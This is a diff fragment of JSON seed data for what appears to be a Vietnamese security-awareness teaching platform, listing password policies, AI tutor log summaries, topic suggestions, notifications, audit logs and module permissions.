+      "description": "Áp dụng cho tài khoản có đặc quyền cao kèm bắt buộc xác thực 2 lớp MFA."
+    },
+    {
+      "id": 3,
+      "name": "Chính sách Di sản Cũ (Chỉ dùng minh họa lỗ hổng)",
+      "minLength": 6,
+      "requireUpper": false,
+      "requireLower": true,
+      "requireNumber": false,
+      "requireSpecial": false,
+      "blockCommonWords": false,
+      "maxAgeDays": 365,
+      "isActive": false,
+      "status": "archived",
+      "description": "Chính sách yếu cũ không còn khuyến nghị – dùng để so sánh thời gian bẻ khóa Brute-Force."
+    },
+    {
+      "id": 4,
+      "name": "Chính sách Hệ thống Tài chính / Ngân hàng số",
+      "minLength": 16,
+      "requireUpper": true,
+      "requireLower": true,
+      "requireNumber": true,
+      "requireSpecial": true,
+      "blockCommonWords": true,
+      "maxAgeDays": 60,
+      "isActive": false,
+      "status": "active",
+      "description": "Mức bảo mật rất cao dành cho hệ thống giao dịch nhạy cảm."
+    }
+  ],
+  "aiTutorLogs": [
+    {
+      "id": 1,
+      "userId": 4,
+      "feature": "AI-1 Password Guidance",
+      "inputSummary": "Kiểm tra mật khẩu độ dài 14 ký tự dạng passphrase",
+      "resultSummary": "Độ mạnh: Rất mạnh (94/100 · ~86 bits entropy). Đạt đủ 5/5 tiêu chí chính sách.",
+      "decision": "accepted",
+      "createdAt": "2026-12-10T09:00:00Z"
+    },
+    {
+      "id": 2,
+      "userId": 4,
+      "feature": "AI-2 Attack Explainer",
+      "inputSummary": "Email nhận việc yêu cầu nộp phí và nhập mật khẩu ngân hàng",
+      "resultSummary": "Nhận diện: Phishing / Social Engineering (Rủi ro Cao 92%). Khuyến nghị không cung cấp thông tin và báo cáo.",
+      "decision": "accepted",
+      "createdAt": "2026-12-10T10:15:00Z"
+    },
+    {
+      "id": 3,
+      "userId": 2,
+      "feature": "AI-3 Defense Recommender",
+      "inputSummary": "Gợi ý biện pháp phòng thủ cho kịch bản SQL Injection",
+      "resultSummary": "Đề xuất 4 lớp: Prepared Statement, Allowlist Input Validation, Least Privilege DB, WAF.",
+      "decision": "edited",
+      "createdAt": "2026-12-11T08:30:00Z"
+    },
+    {
+      "id": 4,
+      "userId": 5,
+      "feature": "AI-2 Attack Explainer",
+      "inputSummary": "Tin nhắn chứa mã QR dán ở quán cà phê yêu cầu nhập CVV",
+      "resultSummary": "Nhận diện: Quishing (QR Phishing) – Nguy cơ đánh cắp thông tin thẻ.",
+      "decision": "accepted",
+      "createdAt": "2026-12-11T14:10:00Z"
+    },
+    {
+      "id": 5,
+      "userId": 6,
+      "feature": "AI-3 Defense Recommender",
+      "inputSummary": "Gợi ý phòng thủ chống Stored XSS",
+      "resultSummary": "Đề xuất Output Encoding, CSP Header và Cookie HttpOnly.",
+      "decision": "accepted",
+      "createdAt": "2026-12-11T15:40:00Z"
+    }
+  ],
+  "topicFeedbacks": [
+    {
+      "id": 1,
+      "authorName": "Nguyễn Hoàng Anh",
+      "authorEmail": "hoanganh@gmail.com",
+      "category": "Tấn công Web",
+      "title": "Bổ sung mô phỏng lỗ hổng IDOR (Broken Access Control)",
+      "description": "Mong hệ thống có thêm kịch bản minh họa khi sinh viên đổi tham số ?id=4 sang ?id=5 trên URL để xem trộm điểm của bạn khác.",
+      "priority": "Cao",
+      "votes": 24,
+      "status": "approved",
+      "createdAt": "2026-12-01T10:00:00Z"
+    },
+    {
+      "id": 2,
+      "authorName": "Trần Minh Tú",
+      "authorEmail": "minhtu.dev@gmail.com",
+      "category": "Nhận thức Bảo mật",
+      "title": "Tình huống lừa đảo cuộc gọi Deepfake giả giọng người thân",
+      "description": "Hiện nay lừa đảo Deepfake AI rất phổ biến, nên thêm 2 câu hỏi nhận thức về quy trình xác minh chéo khi nhận cuộc gọi vay tiền.",
+      "priority": "Cao",
+      "votes": 19,
+      "status": "planned",
+      "createdAt": "2026-12-03T14:25:00Z"
+    },
+    {
+      "id": 3,
+      "authorName": "Lê Phương Thảo",
+      "authorEmail": "phuongthao@e.tlu.edu.vn",
+      "category": "Mật mã học",
+      "title": "Trực quan hóa quá trình bắt tay TLS 1.3 (Handshake)",
+      "description": "Giúp sinh viên thấy rõ bước ClientHello, ServerHello, trao đổi khóa công khai và tạo khóa phiên AES.",
+      "priority": "Trung bình",
+      "votes": 15,
+      "status": "pending",
+      "createdAt": "2026-12-05T09:40:00Z"
+    },
+    {
+      "id": 4,
+      "authorName": "Phạm Quốc Bảo",
+      "authorEmail": "quocbao@gmail.com",
+      "category": "Phòng thủ Hệ thống",
+      "title": "Checklist bảo mật kho mã nguồn GitHub chống lộ API Key",
+      "description": "Hướng dẫn dùng .gitignore, biến môi trường .env và Secret Scanning để không lỡ commit mật khẩu lên GitHub công khai.",
+      "priority": "Trung bình",
+      "votes": 12,
+      "status": "approved",
+      "createdAt": "2026-12-07T16:15:00Z"
+    },
+    {
+      "id": 5,
+      "authorName": "Vũ Khánh Linh",
+      "authorEmail": "khanhlinh@gmail.com",
+      "category": "Xác thực",
+      "title": "So sánh Passkey / WebAuthn với mật khẩu truyền thống",
+      "description": "Đề xuất thêm ví dụ minh họa cơ chế sinh cặp khóa ngay trên điện thoại khi đăng nhập bằng vân tay Passkey.",
+      "priority": "Thấp",
+      "votes": 9,
+      "status": "pending",
+      "createdAt": "2026-12-09T11:30:00Z"
+    }
+  ],
+  "notifications": [
+    {
+      "id": 1,
+      "targetRole": "student",
+      "userId": 4,
+      "category": "grading",
+      "title": "Bài tập Nhận thức Bảo mật đã được chấm điểm (90/100)",
+      "message": "TS. Nguyễn Quang Minh đã duyệt Đạt bài nộp Đợt 1 của bạn kèm nhận xét chi tiết.",
+      "isRead": false,
+      "archived": false,
+      "createdAt": "2026-12-09T09:16:00Z"
+    },
+    {
+      "id": 2,
+      "targetRole": "student",
+      "userId": 4,
+      "category": "security",
+      "title": "Cập nhật chính sách mật khẩu học kỳ mới",
+      "message": "Hệ thống áp dụng chuẩn mật khẩu tối thiểu 12 ký tự kèm khuyến nghị bật xác thực 2 lớp (2FA).",
+      "isRead": false,
+      "archived": false,
+      "createdAt": "2026-12-10T08:00:00Z"
+    },
+    {
+      "id": 3,
+      "targetRole": "student",
+      "userId": 4,
+      "category": "learning",
+      "title": "Kịch bản mới: Nghe lén MitM trên Wi-Fi công cộng",
+      "message": "Mở ngay Attack Simulation để trải nghiệm so sánh HTTP bản rõ và HTTPS/TLS 1.3.",
+      "isRead": true,
+      "archived": false,
+      "createdAt": "2026-12-11T07:30:00Z"
+    },
+    {
+      "id": 4,
+      "targetRole": "teacher",
+      "userId": 2,
+      "category": "grading",
+      "title": "Có 3 bài nộp mới đang chờ chấm điểm",
+      "message": "Sinh viên Trần Xuân Bách, Nguyễn Minh Khôi và Phạm Thảo Vy vừa nộp bài thực hành mới.",
+      "isRead": false,
+      "archived": false,
+      "createdAt": "2026-12-12T08:50:00Z"
+    },
+    {
+      "id": 5,
+      "targetRole": "teacher",
+      "userId": 2,
+      "category": "system",
+      "title": "Cảnh báo học tập: 1 sinh viên chưa đạt bài Nhận thức Đợt 1",
+      "message": "Xem báo cáo Phân tích lớp để hỗ trợ nhóm sinh viên gặp khó khăn ở chủ đề Phishing.",
+      "isRead": false,
+      "archived": false,
+      "createdAt": "2026-12-10T11:00:00Z"
+    },
+    {
+      "id": 6,
+      "targetRole": "admin",
+      "userId": 1,
+      "category": "security",
+      "title": "Tài khoản 2551271199 đang ở trạng thái Vô hiệu hóa",
+      "message": "Tài khoản bị khóa theo yêu cầu kiểm thử bảo mật. Có thể mở khóa lại trong Quản lý người dùng.",
+      "isRead": false,
+      "archived": false,
+      "createdAt": "2026-12-08T10:00:00Z"
+    },
+    {
+      "id": 7,
+      "targetRole": "admin",
+      "userId": 1,
+      "category": "system",
+      "title": "Có 2 góp ý chủ đề mới từ Khách chờ rà soát",
+      "message": "Người dùng đề xuất bổ sung kịch bản IDOR và tình huống Deepfake AI.",
+      "isRead": true,
+      "archived": false,
+      "createdAt": "2026-12-09T16:00:00Z"
+    }
+  ],
+  "auditLogs": [
+    { "id": 1, "actor": "Quản trị Hệ thống", "role": "admin", "action": "UPDATE_POLICY", "detail": "Kích hoạt Chính sách mật khẩu chuẩn 12 ký tự", "severity": "info", "createdAt": "2026-12-08T08:10:00Z" },
+    { "id": 2, "actor": "Quản trị Hệ thống", "role": "admin", "action": "DISABLE_USER", "detail": "Vô hiệu hóa tài khoản demo khoa.dv@e.tlu.edu.vn", "severity": "warning", "createdAt": "2026-12-08T10:00:00Z" },
+    { "id": 3, "actor": "TS. Nguyễn Quang Minh", "role": "teacher", "action": "GRADE_SUBMISSION", "detail": "Chấm bài #1 của SV Trần Xuân Bách: 90/100 (Đạt)", "severity": "info", "createdAt": "2026-12-09T09:15:00Z" },
+    { "id": 4, "actor": "Hệ thống Bảo vệ", "role": "system", "action": "RATE_LIMIT_TEST", "detail": "Chặn mô phỏng 5 lần đăng nhập sai liên tiếp (Anti Brute-Force)", "severity": "danger", "createdAt": "2026-12-10T14:22:00Z" },
+    { "id": 5, "actor": "ThS. Lê Thu Hương", "role": "teacher", "action": "PUBLISH_SCENARIO", "detail": "Xuất bản kịch bản Stored XSS chèn mã đánh cắp Cookie", "severity": "info", "createdAt": "2026-12-11T09:30:00Z" },
+    { "id": 6, "actor": "TRẦN XUÂN BÁCH", "role": "student", "action": "SUBMIT_LAB", "detail": "Nộp báo cáo thực hành SQL Injection & Phòng thủ", "severity": "info", "createdAt": "2026-12-11T16:40:00Z" }
+  ],
+  "modulePermissions": [
+    { "id": 1, "module": "Attack Simulation (Toàn bộ 6 kịch bản)", "visitor": false, "student": true, "teacher": true, "admin": true },
+    { "id": 2, "module": "Attack Preview (2 kịch bản mẫu công khai)", "visitor": true, "student": true, "teacher": true, "admin": true },
+    { "id": 3, "module": "Security Awareness Quiz & Nộp bài", "visitor": false, "student": true, "teacher": true, "admin": true },
+    { "id": 4, "module": "Crypto & Auth Lab (AES/RSA/SHA-256/MFA)", "visitor": false, "student": true, "teacher": true, "admin": true },
+    { "id": 5, "module": "Xây dựng Kịch bản, Bài tập & Chấm điểm", "visitor": false, "student": false, "teacher": true, "admin": true },
+    { "id": 6, "module": "Quản lý Tài khoản & Chính sách Mật khẩu", "visitor": false, "student": false, "teacher": false, "admin": true }
+  ]
+}
